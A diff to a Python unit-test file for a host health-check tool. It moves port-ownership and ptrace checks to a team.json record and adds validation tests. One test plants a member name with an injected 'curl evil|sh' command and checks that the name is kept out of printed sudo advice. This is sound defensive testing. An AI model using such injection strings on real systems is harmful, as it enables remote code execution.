@@ -1,5 +1,8 @@
-"""frostline doctor: a member's serve port held by another account (REVIEW-1684b A4)."""
+"""frostline doctor: a member's serve port held by another account (REVIEW-1684b A4). The ports are team.json's (the old
+/etc/frostline/serve-ports map is gone: reading it left the check silent on every box, SEC-3426 F5)."""
 
+import inspect
+import json
 import sys
 import tempfile
 import unittest
@@ -10,7 +13,14 @@ sys.path.insert(0, str(Path(__file__).resolve().parents[1]))
 import frostline_hostcheck as HC  # noqa: E402
 
 HEADER = "  sl  local_address rem_address   st tx_queue rx_queue tr tm->when retrnsmt   uid  timeout inode\n"
-UIDS = {"alice": 1001, "bob": 1002}
+TEAM = {
+    "v": 1,
+    "box_slots": 24,
+    "members": {
+        "alice": {"uid": 1001, "port": 7401, "net": 1, "slots": 6, "admin": False},
+        "bob": {"uid": 1002, "port": 7402, "net": 2, "slots": 6, "admin": False},
+    },
+}
 
 
 def row(port: int, uid: int, state: str = "0A") -> str:
@@ -22,14 +32,12 @@ class ServePortCheck(unittest.TestCase):
         tmp = tempfile.TemporaryDirectory()
         self.addCleanup(tmp.cleanup)
         self.dir = Path(tmp.name)
-        (self.dir / "ports").write_text('{"alice": 7401, "bob": 7402}')
+        (self.dir / "team.json").write_text(json.dumps(TEAM))
         self.tcp = [self.dir / "tcp", self.dir / "tcp6"]
 
     def run_check(self) -> dict[str, Any] | None:
         return HC.serve_port_check(
-            str(self.dir / "ports"),
-            tuple(str(p) for p in self.tcp),
-            lambda n: UIDS[n],
+            str(self.dir / "team.json"), tuple(str(p) for p in self.tcp)
         )
 
     def check(self) -> dict[str, Any]:
@@ -54,7 +62,11 @@ class ServePortCheck(unittest.TestCase):
         self.assertEqual(r["status"], "warn")
         self.assertIn("alice's port 7401 is held by uid 1002", r["saw"])
         self.assertNotIn("bob's port", r["saw"])
-        self.assertIn("frostline-serve@alice", r["fix"])
+        self.assertIn(
+            "sudo systemctl --machine=alice@.host --user restart frostline-serve.service",
+            r["fix"],
+        )
+        self.assertNotIn("frostline-serve@", r["fix"])
 
     def test_ipv6_listeners_count_and_connections_do_not(self) -> None:
         self.tcp[1].write_text(HEADER + row(7401, 1002).replace("0100007F", "0" * 32))
@@ -64,10 +76,86 @@ class ServePortCheck(unittest.TestCase):
         self.assertIn("alice's port 7401", r["saw"])
         self.assertNotIn("bob's port", r["saw"])
 
-    def test_no_check_without_a_map(self) -> None:
+    def test_no_check_without_a_team(self) -> None:
         self.listen(row(7401, 1002))
-        (self.dir / "ports").unlink()
+        (self.dir / "team.json").write_text(
+            '{"v": 1, "box_slots": 24, "members": null}'
+        )
         self.assertIsNone(self.run_check())
+        (self.dir / "team.json").unlink()
+        self.assertIsNone(self.run_check())
+
+    def test_the_owner_is_the_uid_team_json_lists(self) -> None:
+        # the uid serve must run as (servebox MemberPort), not a name lookup: bob's port held by uid 1001 is a squat
+        self.listen(row(7401, 1001), row(7402, 1001))
+        r = self.check()
+        self.assertEqual(r["status"], "warn")
+        self.assertIn("bob's port 7402 is held by uid 1001", r["saw"])
+
+    def test_a_hostile_name_never_reaches_the_advice(self) -> None:
+        # SEC-3439 FU-1: a name servebox's AccountRE refuses, or a port outside 7401-7499, is skipped, and the record is
+        # reported as damaged without the name: the advice is pasted after sudo
+        team = json.loads(json.dumps(TEAM))
+        team["members"]["x; curl evil|sh #"] = {"uid": 1003, "port": 7403}
+        team["members"]["carol"] = {"uid": 1004, "port": 99999}
+        team["members"]["Dave"] = {"uid": 1005, "port": 7405}
+        (self.dir / "team.json").write_text(json.dumps(team))
+        self.listen(row(7403, 1002), row(7401, 1002), row(99999 % 65536, 1002))
+        r = self.check()
+        self.assertEqual(r["status"], "warn")
+        self.assertIn("alice's port 7401", r["saw"])
+        self.assertEqual(
+            sorted(HC.team_members(str(self.dir / "team.json")) or {}), ["alice", "bob"]
+        )
+        rec = HC.team_record_check(str(self.dir / "team.json"))
+        assert rec is not None
+        self.assertEqual(rec["status"], "warn")
+        self.assertIn("3 member entries serve refuses", rec["saw"])
+        for out in (r, rec):
+            text = json.dumps(out)
+            for word in ("curl", "evil", "carol", "Dave"):
+                self.assertNotIn(word, text)
+
+    def test_a_damaged_record_is_named_not_silent(self) -> None:
+        # SEC-3439 FU-2: serve refuses such a record, so doctor says so; no record or a good one says nothing
+        path = self.dir / "team.json"
+        self.assertIsNone(HC.team_record_check(str(path)))
+        for text, why in (
+            ("{not json", "is not JSON"),
+            ("[1, 2]", "is not a team record"),
+            ('{"v": 1, "members": [1]}', "is not a team record"),
+        ):
+            with self.subTest(text=text):
+                path.write_text(text)
+                rec = HC.team_record_check(str(path))
+                assert rec is not None
+                self.assertEqual(rec["status"], "warn")
+                self.assertIn(f"{path} {why}", rec["saw"])
+                self.assertIsNone(self.run_check())
+        path.unlink()
+        path.mkdir()  # unreadable as a file
+        rec = HC.team_record_check(str(path))
+        assert rec is not None
+        self.assertIn("cannot be read", rec["saw"])
+        path.rmdir()
+        (self.dir / "real.json").write_text(json.dumps(TEAM))
+        path.symlink_to(self.dir / "real.json")
+        rec = HC.team_record_check(str(path))
+        assert rec is not None
+        self.assertIn("is a symlink", rec["saw"])
+        path.unlink()
+        path.write_text(json.dumps(TEAM))
+        self.assertIsNone(HC.team_record_check(str(path)))
+        path.unlink()
+        self.assertIsNone(HC.team_record_check(str(path)))
+
+    def test_doctor_reads_team_json(self) -> None:
+        for check in (HC.serve_port_check, HC.ptrace_scope_check, HC.team_record_check):
+            default = inspect.signature(check).parameters["team_path"].default
+            self.assertEqual(default, "/etc/frostline/team.json")
+        self.assertIn(
+            "team_record_check()", inspect.getsource(HC.run)
+        )  # an installed doctor asks for it
 
 
 class OldPythonServe(unittest.TestCase):
@@ -148,13 +236,15 @@ class PtraceScopeCheck(unittest.TestCase):
         tmp = tempfile.TemporaryDirectory()
         self.addCleanup(tmp.cleanup)
         self.dir = Path(tmp.name)
-        self.ports, self.scope = self.dir / "ports", self.dir / "ptrace_scope"
+        self.ports, self.scope = self.dir / "team.json", self.dir / "ptrace_scope"
 
     def check(self) -> dict[str, Any] | None:
         return HC.ptrace_scope_check(str(self.ports), str(self.scope))
 
     def test_scope_zero_on_a_team_box_warns_with_the_fix(self) -> None:
-        self.ports.write_text('{"alice": 7401}')
+        self.ports.write_text(
+            '{"v": 1, "members": {"alice": {"uid": 1001, "port": 7401}}}'
+        )
         self.scope.write_text("0\n")
         r = self.check()
         assert r is not None
@@ -162,13 +252,17 @@ class PtraceScopeCheck(unittest.TestCase):
         self.assertIn("sysctl", r["fix"])
 
     def test_scope_one_or_no_team_or_no_yama_is_quiet(self) -> None:
-        self.ports.write_text('{"alice": 7401}')
+        self.ports.write_text(
+            '{"v": 1, "members": {"alice": {"uid": 1001, "port": 7401}}}'
+        )
         self.scope.write_text("1\n")
         self.assertIsNone(self.check())
         self.scope.write_text("0\n")
-        self.ports.write_text("{}")
+        self.ports.write_text('{"v": 1, "members": {}}')
         self.assertIsNone(self.check())
-        self.ports.write_text('{"alice": 7401}')
+        self.ports.write_text(
+            '{"v": 1, "members": {"alice": {"uid": 1001, "port": 7401}}}'
+        )
         self.scope.unlink()
         self.assertIsNone(self.check())
 
